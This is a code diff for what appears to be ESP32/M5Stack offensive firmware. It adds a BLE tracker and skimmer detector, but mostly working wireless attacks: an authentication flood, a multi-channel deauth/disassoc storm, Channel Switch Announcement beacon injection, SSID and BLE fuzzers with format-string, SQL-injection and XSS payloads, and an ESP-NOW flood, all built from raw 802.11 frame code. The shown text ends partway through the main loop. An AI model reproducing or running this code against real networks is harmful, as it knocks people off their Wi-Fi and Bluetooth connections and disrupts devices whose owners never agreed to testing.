+// trackers (AirTag, SmartTag, Tile, Chipolo, Find My) or skimmer suspects
+// (HC-05/06, HM-10). Shows RSSI proximity and plays alert tones.
+
+void drawDetectScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BLE DETECT", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  int threats = 0;
+  for (int i = 0; i < bleCount; i++)
+    if (bleDevices[i].tracker || bleDevices[i].kind == "Skimmer suspect" || bleDevices[i].kind == "Flipper")
+      threats++;
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(threats > 0 ? C_DANGER : C_OK, C_BG);
+  M5.Lcd.drawString(threats > 0 ? "!! THREATS DETECTED !!" : "Scanning... no threats yet", 8, 30);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(String(bleCount) + " total / " + String(threats) + " threats / " + String(detectAlerts) + " alerts", 8, 42);
+
+  int y = 56;
+  int shown = 0;
+  for (int i = 0; i < bleCount && shown < 4; i++) {
+    BleDevice &d = bleDevices[i];
+    if (!d.tracker && d.kind != "Skimmer suspect" && d.kind != "Flipper") continue;
+    shown++;
+    const char *prox = (d.rssi > -50) ? "NEAR" : (d.rssi > -70) ? "MED " : "FAR ";
+    uint16_t proxCol = (d.rssi > -50) ? C_DANGER : (d.rssi > -70) ? C_ACCENT2 : C_OK;
+    M5.Lcd.setTextColor(proxCol, C_BG);
+    M5.Lcd.drawString(prox, 8, y);
+    M5.Lcd.setTextColor(C_BONE, C_BG);
+    String label = d.kind;
+    if (label.length() > 16) label = label.substring(0, 16);
+    M5.Lcd.drawString(label, 42, y);
+    M5.Lcd.setTextColor(C_MUTED, C_BG);
+    M5.Lcd.drawString(String(d.rssi) + "dB", 180, y);
+    // RSSI bar
+    int barW = max(1, min(40, (int)((d.rssi + 100) * 40 / 60)));
+    M5.Lcd.fillRect(196, y + 1, barW, 6, proxCol);
+    y += 18;
+  }
+  if (shown == 0) {
+    M5.Lcd.setTextColor(C_ASH, C_BG);
+    M5.Lcd.drawString("No trackers, skimmers, or", 30, 72);
+    M5.Lcd.drawString("Flippers in range.", 50, 84);
+  }
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startBleDetect() {
+  bleResetList();
+  detectAlerts = 0;
+  detectLastThreats = 0;
+  appState = ST_BLE_DETECT;
+  BLE.begin("");
+  BLEScan scan = BLE.getScan();
+  scan.setActiveScan(true);
+  scan.setInterval(100);
+  scan.setWindow(99);
+  scan.onResult(bleOnResult);
+  scan.start(0);
+  lastDetectRedraw = millis();
+  lastTick = millis();
+  drawDetectScreen();
+}
+
+void stopBleDetect() {
+  BLEScan scan = BLE.getScan();
+  scan.stop();
+  BLE.end();
+}
+
+// ======================= BLE Fuzzer (malformed advertisement testing) =======================
+// Sends BLE advertisements with intentionally malformed payloads to test the
+// robustness of nearby BLE stacks: oversized names, invalid flags, corrupted
+// manufacturer data, random UUIDs, edge-case lengths. Authorized testing only.
+
+static const struct {
+  const char *label;
+  int dataLen;
+  uint8_t data[28];
+} BLE_FUZZ_PATTERNS[] = {
+  {"OverLongName", 0, {}},
+  {"InvalidFlags", 1, {0xFF}},
+  {"AllZeros", 20, {0}},
+  {"AllOnes", 20, {0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF}},
+  {"NullCompany", 4, {0x00,0x00,0x00,0x00}},
+  {"HugeCompanyID", 6, {0xFF,0xFF,0xDE,0xAD,0xBE,0xEF}},
+  {"FmtString", 10, {'%','s','%','s','%','n','%','x','%','d'}},
+  {"CtrlChars", 8, {0x01,0x02,0x03,0x04,0x05,0x06,0x07,0x08}},
+};
+#define BLE_FUZZ_N (sizeof(BLE_FUZZ_PATTERNS)/sizeof(BLE_FUZZ_PATTERNS[0]))
+
+void drawBleFuzzScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("BLE FUZZER", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  int pidx = (bleFuzzSent > 0) ? (int)((bleFuzzSent - 1) % BLE_FUZZ_N) : 0;
+  M5.Lcd.drawString("Pattern: " + String(BLE_FUZZ_PATTERNS[pidx].label), 8, 34);
+  M5.Lcd.drawString(String(BLE_FUZZ_N) + " fuzz patterns rotating", 8, 48);
+  M5.Lcd.drawString("Oversized, nulls, ctrl, fmt...", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("FUZZ ADVERTS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(bleFuzzSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startBleFuzz() {
+  bleFuzzSent = 0; lastBleFuzz = 0;
+  appState = ST_BLE_FUZZ;
+  BLE.begin("");
+  lastTick = millis();
+  drawBleFuzzScreen();
+}
+
+void stopBleFuzz() {
+  BLE.getAdvertising().stop();
+  BLE.end();
+}
+
 // ======================= Network Scanner (ARP) =======================
 #include "lwip/etharp.h"
 #include "lwip/netif.h"
@@ -6826,6 +7411,345 @@ void stopPwnaDet() {
   WiFi.mode(WIFI_OFF);
 }
 
+// ======================= Auth Flood (Phantom32-inspired) =======================
+// Sends a storm of open-system authentication request frames to a target AP,
+// filling its association table. Uses the same scan results as Evil Twin.
+// Authorized security testing only.
+
+static uint8_t authFrame[30] = {
+  0xB0, 0x00, 0x00, 0x00,              // frame control (authentication) + duration
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // dst = target BSSID (patched)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // src = random STA (patched)
+  0x00, 0x00, 0x00, 0x00, 0x00, 0x00,  // BSSID = target (patched)
+  0x00, 0x00,                          // seq (patched)
+  0x00, 0x00,                          // auth algorithm: open system
+  0x01, 0x00,                          // auth seq number: 1 (request)
+  0x00, 0x00                           // status: success
+};
+
+void drawAuthFloodScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("AUTH FLOOD", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  String tgt = (authFloodTarget >= 0 && authFloodTarget < scanCount) ? scanSsid[authFloodTarget] : "?";
+  M5.Lcd.drawString("Target: " + tgt, 8, 34);
+  M5.Lcd.drawString("Flooding open-system auth frames", 8, 48);
+  M5.Lcd.drawString("to exhaust AP association table.", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("AUTH FRAMES SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(authFloodSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startAuthFlood() {
+  if (scanCount == 0) { toastMsg("Scan first!"); return; }
+  authFloodTarget = 0;
+  authFloodSent = 0; lastAuthFlood = 0;
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("vexzord");
+  reconChannel = scanCh[authFloodTarget] ? scanCh[authFloodTarget] : 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  appState = ST_AUTH_FLOOD;
+  lastTick = millis();
+  drawAuthFloodScreen();
+}
+
+void stopAuthFlood() {
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
+// ======================= Deauth Storm (Phantom32-inspired) =======================
+// Multi-target sustained deauth: hops through every AP discovered in the last scan
+// and sends deauth bursts to each one. Covers all channels automatically.
+
+void drawStormScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("DEAUTH STORM", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Targets: " + String(scanCount) + " APs from last scan", 8, 34);
+  M5.Lcd.drawString("Cycling deauth+disassoc on all", 8, 48);
+  M5.Lcd.drawString("channels. Full-spectrum storm.", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("DEAUTH FRAMES SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(stormSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startDeauthStorm() {
+  if (scanCount == 0) { toastMsg("Scan first!"); return; }
+  stormSent = 0; lastStorm = 0; stormChIdx = 0;
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("vexzord");
+  reconChannel = scanCh[0] ? scanCh[0] : 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  appState = ST_DEAUTH_STORM;
+  lastTick = millis();
+  drawStormScreen();
+}
+
+void stopDeauthStorm() {
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
+// ======================= CSA Attack (Phantom32-inspired) =======================
+// Channel Switch Announcement: injects beacons that carry a CSA information
+// element (IE 37), telling clients the AP is moving to another channel. Clients
+// that honor CSA hop away and lose connectivity. Targets a specific AP from the
+// scan list. Authorized testing only.
+
+void drawCsaScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("CSA ATTACK", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  String tgt = (csaTarget >= 0 && csaTarget < scanCount) ? scanSsid[csaTarget] : "?";
+  M5.Lcd.drawString("Target: " + tgt, 8, 34);
+  M5.Lcd.drawString("Injecting Channel Switch", 8, 48);
+  M5.Lcd.drawString("Announcement -> ch" + String(csaNewChan), 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("CSA BEACONS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(csaSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+int buildCsaBeacon(const char *ssid, uint8_t origCh, const uint8_t *bssid, uint8_t newCh) {
+  int n = buildBeacon(ssid, origCh, bssid);
+  beaconBuf[n++] = 37;               // CSA element ID
+  beaconBuf[n++] = 3;                // length
+  beaconBuf[n++] = 1;                // channel switch mode (clients must stop TX)
+  beaconBuf[n++] = newCh;            // new channel number
+  beaconBuf[n++] = 1;                // switch count (immediate)
+  return n;
+}
+
+void startCsaAttack() {
+  if (scanCount == 0) { toastMsg("Scan first!"); return; }
+  csaTarget = 0;
+  csaSent = 0; lastCsa = 0;
+  uint8_t origCh = scanCh[csaTarget] ? scanCh[csaTarget] : 1;
+  csaNewChan = (origCh >= 11) ? 1 : origCh + 2;
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("vexzord");
+  esp_wifi_set_channel(origCh, WIFI_SECOND_CHAN_NONE);
+  appState = ST_CSA_ATTACK;
+  lastTick = millis();
+  drawCsaScreen();
+}
+
+void stopCsaAttack() {
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
+// ======================= SSID Fuzzer (Phantom32-inspired) =======================
+// Transmits beacons with deliberately malformed SSIDs to test how nearby APs
+// and clients handle edge cases: oversized SSIDs (past 32 bytes), embedded
+// nulls, format-string specifiers, Unicode torture, and empty names.
+
+static const char* FUZZ_PATTERNS[] = {
+  "AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA",  // 52 chars - exceeds 32 limit
+  "%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s%s",                     // format string
+  "%n%n%n%n%n%n%n%n",                                     // write-format
+  "\x00\x00\x00\x00\x00\x00\x00\x00",                     // null bytes
+  "'\";--DROP TABLE wifi;",                                // SQL-like
+  "<script>alert(1)</script>",                             // XSS
+  "\xff\xfe\xfd\xfc\xfb\xfa",                             // high bytes
+  "",                                                      // empty SSID
+  "\x01\x02\x03\x04\x05\x06\x07\x08",                     // control chars
+  "A\x00B\x00C\x00D\x00E",                                // embedded nulls in text
+};
+#define FUZZ_N ((int)(sizeof(FUZZ_PATTERNS) / sizeof(FUZZ_PATTERNS[0])))
+
+void drawFuzzScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("SSID FUZZER", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString(String(FUZZ_N) + " fuzz patterns rotating ch" + String((int)reconChannel), 8, 34);
+  M5.Lcd.drawString("Oversized SSIDs, format strings,", 8, 48);
+  M5.Lcd.drawString("nulls, control chars, XSS...", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("FUZZ BEACONS SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(fuzzSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+int buildFuzzBeacon(const uint8_t *payload, int payloadLen, uint8_t ch, const uint8_t *bssid) {
+  int n = 0;
+  beaconBuf[n++] = 0x80; beaconBuf[n++] = 0x00;
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = 0x00;
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = 0xFF;
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = bssid[i];
+  for (int i = 0; i < 6; i++) beaconBuf[n++] = bssid[i];
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = 0x00;
+  for (int i = 0; i < 8; i++) beaconBuf[n++] = 0x00;
+  beaconBuf[n++] = 0x64; beaconBuf[n++] = 0x00;
+  beaconBuf[n++] = 0x01; beaconBuf[n++] = 0x04;
+  int sl = payloadLen; if (sl > 60) sl = 60;
+  beaconBuf[n++] = 0x00; beaconBuf[n++] = (uint8_t)sl;
+  memcpy(beaconBuf + n, payload, sl); n += sl;
+  beaconBuf[n++] = 0x01; beaconBuf[n++] = 0x08;
+  beaconBuf[n++] = 0x82; beaconBuf[n++] = 0x84; beaconBuf[n++] = 0x8b; beaconBuf[n++] = 0x96;
+  beaconBuf[n++] = 0x24; beaconBuf[n++] = 0x30; beaconBuf[n++] = 0x48; beaconBuf[n++] = 0x6c;
+  beaconBuf[n++] = 0x03; beaconBuf[n++] = 0x01; beaconBuf[n++] = ch;
+  return n;
+}
+
+void startSsidFuzz() {
+  WiFi.mode(WIFI_AP);
+  WiFi.softAP("vexzord");
+  reconChannel = 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  fuzzSent = 0; lastFuzz = 0;
+  appState = ST_SSID_FUZZ;
+  lastTick = millis(); lastHop = millis();
+  drawFuzzScreen();
+}
+
+void stopSsidFuzz() {
+  WiFi.softAPdisconnect(true);
+  WiFi.mode(WIFI_OFF);
+}
+
+// ======================= ESP-NOW Flood (Phantom32-inspired) =======================
+// Floods ESP-NOW vendor action frames to the broadcast address. ESP-NOW devices
+// in range see a torrent of unsolicited data, testing their receive handlers.
+// Uses the ESP-IDF esp_now API for frame generation.
+
+static uint8_t espnowPayload[200];
+
+static void espnowSendCb(const uint8_t *mac, esp_now_send_status_t status) {
+  (void)mac; (void)status;
+}
+
+void drawEspnowScreen() {
+  fillBgBand(0, 135);
+  fillVGrad(0, 0, 240, 26, C_HDR_TOP, C_HDR_BOT);
+  M5.Lcd.setTextDatum(MC_DATUM);
+  M5.Lcd.setTextSize(2);
+  M5.Lcd.setTextColor(TFT_WHITE);
+  M5.Lcd.drawString("ESPNOW FLOOD", 112, 13);
+  drawBatteryAt(206, 6, TFT_WHITE, C_HDR_TOP);
+
+  M5.Lcd.setTextDatum(TL_DATUM);
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED, C_BG);
+  M5.Lcd.drawString("Broadcasting ESP-NOW frames", 8, 34);
+  M5.Lcd.drawString("200-byte random payloads on", 8, 48);
+  M5.Lcd.drawString("ch" + String((int)reconChannel) + " to broadcast addr", 8, 60);
+
+  M5.Lcd.fillRoundRect(8, 78, 224, 34, 8, C_CARD);
+  M5.Lcd.setTextColor(C_MUTED, C_CARD);
+  M5.Lcd.drawString("ESPNOW FRAMES SENT", 16, 84);
+  M5.Lcd.setTextSize(3);
+  M5.Lcd.setTextColor(C_COUNT, C_CARD);
+  M5.Lcd.drawString(String(espnowSent), 16, 93);
+
+  M5.Lcd.setTextSize(1);
+  M5.Lcd.setTextColor(C_MUTED);
+  M5.Lcd.setTextDatum(BL_DATUM);
+  M5.Lcd.drawString("holdB:back", 6, 134);
+  drawBloodFrame();
+}
+
+void startEspnowFlood() {
+  WiFi.mode(WIFI_STA);
+  WiFi.disconnect(false);
+  delay(50);
+  reconChannel = 1;
+  esp_wifi_set_channel(reconChannel, WIFI_SECOND_CHAN_NONE);
+  if (!espnowInit) {
+    esp_now_init();
+    esp_now_register_send_cb(espnowSendCb);
+    esp_now_peer_info_t peer = {};
+    memset(peer.peer_addr, 0xFF, 6);
+    peer.channel = 0;
+    peer.encrypt = false;
+    esp_now_add_peer(&peer);
+    espnowInit = true;
+  }
+  espnowSent = 0; lastEspnow = 0;
+  appState = ST_ESPNOW_FLOOD;
+  lastTick = millis(); lastHop = millis();
+  drawEspnowScreen();
+}
+
+void stopEspnowFlood() {
+  if (espnowInit) {
+    esp_now_deinit();
+    espnowInit = false;
+  }
+  WiFi.mode(WIFI_OFF);
+}
+
 // ======================= BLE HID keyboard (WiFi Duck over BLE) =======================
 // When duckBle is true the DuckyScript interpreter sends keystrokes over BLE
 // (Bluetooth keyboard) instead of USB HID. The operator still controls it
@@ -7191,7 +8115,7 @@ int currentMenuCount() {
   if (appState == ST_MENU_MAIN)   return 5;  // Evil Portal / WiFi Duck / Recon / Config / Exit
   if (appState == ST_MENU_PORTAL) return 6;  // Start / Evil Twin / Capture WPA / Info / Reset / Back
   if (appState == ST_MENU_DUCK)   return 4;  // Start Duck / BLE Duck / Info / Back
-  if (appState == ST_MENU_RECON)  return 16; // Probe Sniffer / Beacon Flood / Karma / BLE Scan / BLE Spam / Net Scan / BLE Clone / Pkt Monitor / Deauth Detect / Station Sniff / Port Scan / SSDP / DNS Log / Pwna Detect / IR Lab / Back
+  if (appState == ST_MENU_RECON)  return 25; // ... + BLE Flood / Sour Apple / BLE Detect / BLE Fuzzer / Back
   if (appState == ST_MENU_IR)     return 4;  // Learn Signal / Replay Saved / Delete Saved / Back
   return 7;                                  // Beep / Ambient / LED / Brightness / Flip / MAC Random / Back
 }
@@ -7227,9 +8151,13 @@ void menuItem(int i, String &label, int &icon) {
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_RECON) {
     const char* L[] = {"Probe Sniffer", "Beacon Flood", "Karma", "BLE Scan", "BLE Spam", "Net Scanner", "BLE Clone",
-                        "Pkt Monitor", "Deauth Detect", "Station Sniff", "Port Scan", "SSDP Discover", "DNS Logger", "Pwna Detect", "IR Lab", "Back"};
+                        "Pkt Monitor", "Deauth Detect", "Station Sniff", "Port Scan", "SSDP Discover", "DNS Logger", "Pwna Detect", "IR Lab",
+                        "Auth Flood", "Deauth Storm", "CSA Attack", "SSID Fuzzer", "ESPNOW Flood",
+                        "BLE Flood", "Sour Apple", "BLE Detect", "BLE Fuzzer", "Back"};
     const int   I[] = {IC_TWIN, IC_TWIN, IC_KEY, IC_TWIN, IC_TWIN, IC_TWIN, IC_TWIN,
-                        IC_TWIN, IC_KEY, IC_TWIN, IC_TWIN, IC_TWIN, IC_TWIN, IC_KEY, IC_TWIN, IC_BACK};
+                        IC_TWIN, IC_KEY, IC_TWIN, IC_TWIN, IC_TWIN, IC_TWIN, IC_KEY, IC_TWIN,
+                        IC_KEY, IC_KEY, IC_KEY, IC_TWIN, IC_TWIN,
+                        IC_TWIN, IC_KEY, IC_KEY, IC_TWIN, IC_BACK};
     label = L[i]; icon = I[i];
   } else if (appState == ST_MENU_PORTAL) {
     const char* L[] = {"Start Portal", "Evil Twin", "Capture WPA", "Device Info", "Reset Captures", "Back"};
@@ -7897,7 +8825,7 @@ void startIrMenu() {
 void selectCurrent() {
   // "Back" rows groan descending; the sound toggle only confirms when it
   // ends up ON (turning sound off stays silent, as it should).
-  bool isBack = (appState == ST_MENU_RECON  && menuSel == 15) ||
+  bool isBack = (appState == ST_MENU_RECON  && menuSel == 24) ||
                 (appState == ST_MENU_IR     && menuSel == 3)  ||
                 (appState == ST_MENU_PORTAL && menuSel == 5)  ||
                 (appState == ST_MENU_DUCK   && menuSel == 3)  ||
@@ -7927,6 +8855,15 @@ void selectCurrent() {
     else if (menuSel == 12) { startDnsLog(); }
     else if (menuSel == 13) { startPwnaDet(); }
     else if (menuSel == 14) { startIrMenu(); }
+    else if (menuSel == 15) { startAuthFlood(); }
+    else if (menuSel == 16) { startDeauthStorm(); }
+    else if (menuSel == 17) { startCsaAttack(); }
+    else if (menuSel == 18) { startSsidFuzz(); }
+    else if (menuSel == 19) { startEspnowFlood(); }
+    else if (menuSel == 20) { startBleFlood(); }
+    else if (menuSel == 21) { startSourApple(); }
+    else if (menuSel == 22) { startBleDetect(); }
+    else if (menuSel == 23) { startBleFuzz(); }
     else                    { appState = ST_MENU_MAIN; menuSel = 2; drawMenu(true); }
   } else if (appState == ST_MENU_IR) {
     if (menuSel == 0)      { startIrLearn(); }
@@ -8438,6 +9375,267 @@ void loop() {
     if (changed || (millis() - lastTick) > 1000) {
       lastTick = millis();
       drawPwnaScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_AUTH_FLOOD) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopAuthFlood();
+      appState = ST_MENU_RECON; menuSel = 15; drawMenu(true);
+      return;
+    }
+    if (M5.BtnA.wasPressed() && scanCount > 1) {
+      authFloodTarget = (authFloodTarget + 1) % scanCount;
+      uint8_t ch = scanCh[authFloodTarget] ? scanCh[authFloodTarget] : 1;
+      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+    }
+    if ((millis() - lastAuthFlood) >= 50) {
+      lastAuthFlood = millis();
+      static uint16_t authSeq = 0;
+      for (int i = 0; i < 20; i++) {
+        authSeq++;
+        memcpy(authFrame + 4,  scanBssid[authFloodTarget], 6);
+        uint8_t fakeSta[6] = { 0xDE, (uint8_t)random(256), (uint8_t)random(256),
+                               (uint8_t)random(256), (uint8_t)random(256), (uint8_t)i };
+        memcpy(authFrame + 10, fakeSta, 6);
+        memcpy(authFrame + 16, scanBssid[authFloodTarget], 6);
+        authFrame[22] = (uint8_t)(authSeq << 4);
+        authFrame[23] = (uint8_t)(authSeq >> 4);
+        esp_wifi_80211_tx(WIFI_IF_AP, authFrame, sizeof(authFrame), false);
+        authFloodSent++;
+      }
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawAuthFloodScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_DEAUTH_STORM) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopDeauthStorm();
+      appState = ST_MENU_RECON; menuSel = 16; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastStorm) >= 80) {
+      lastStorm = millis();
+      int idx = stormChIdx % scanCount;
+      uint8_t ch = scanCh[idx] ? scanCh[idx] : 1;
+      esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+      static uint16_t stormSeq = 0;
+      static const uint8_t reasons[] = { 1, 7, 4 };
+      memcpy(deauthFrame + 10, scanBssid[idx], 6);
+      memcpy(deauthFrame + 16, scanBssid[idx], 6);
+      for (int i = 0; i < 6; i++) {
+        stormSeq++;
+        deauthFrame[22] = (uint8_t)(stormSeq << 4);
+        deauthFrame[23] = (uint8_t)(stormSeq >> 4);
+        deauthFrame[24] = reasons[i % 3];
+        deauthFrame[25] = 0x00;
+        deauthFrame[0] = 0xC0;
+        esp_wifi_80211_tx(WIFI_IF_AP, deauthFrame, sizeof(deauthFrame), false);
+        deauthFrame[0] = 0xA0;
+        esp_wifi_80211_tx(WIFI_IF_AP, deauthFrame, sizeof(deauthFrame), false);
+        stormSent += 2;
+      }
+      stormChIdx++;
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawStormScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_CSA_ATTACK) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopCsaAttack();
+      appState = ST_MENU_RECON; menuSel = 17; drawMenu(true);
+      return;
+    }
+    if (M5.BtnA.wasPressed() && scanCount > 1) {
+      csaTarget = (csaTarget + 1) % scanCount;
+      uint8_t origCh = scanCh[csaTarget] ? scanCh[csaTarget] : 1;
+      csaNewChan = (origCh >= 11) ? 1 : origCh + 2;
+      esp_wifi_set_channel(origCh, WIFI_SECOND_CHAN_NONE);
+    }
+    if ((millis() - lastCsa) >= 100) {
+      lastCsa = millis();
+      uint8_t origCh = scanCh[csaTarget] ? scanCh[csaTarget] : 1;
+      int ln = buildCsaBeacon(scanSsid[csaTarget].c_str(), origCh, scanBssid[csaTarget], csaNewChan);
+      for (int i = 0; i < 5; i++) {
+        esp_wifi_80211_tx(WIFI_IF_AP, beaconBuf, ln, false);
+        csaSent++;
+      }
+    }
+    if ((millis() - lastTick) > 400) {
+      lastTick = millis();
+      drawCsaScreen();
+    }
+    return;
+  }
+
+  if (appState == ST_SSID_FUZZ) {
+    if (M5.BtnB.pressedFor(800)) {
+      stopSsidFuzz();
+      appState = ST_MENU_RECON; menuSel = 18; drawMenu(true);
+      return;
+    }
+    if ((millis() - lastFuzz) >= 100) {
+      lastFuzz = millis();
+      for (int i = 0; i < FUZZ_N; i++) {
+        uint8_t bssid[6] = { 0x02, (uint8_t)random(256), (uint8_t)random(256),
+                             (uint8_t)random(256), (uint8_t)random(256), (uint8_t)i };
+        int plen = strlen(FUZZ_PATTERNS[i]);
+        int ln = buildFuzzBeacon((const uint8_t*)FUZZ_PATTERNS[i], plen, reconChannel, bssid);
+        esp_wifi_80211_tx(WIFI_IF_AP, beaconBuf, ln, false);
+        fuzzSent++;
+      }
+    }
+    if ((millis() - lastHop) > 200) {
+      lastHop = millis();
+      reconChannel = (reconChannel % 11) + 1;
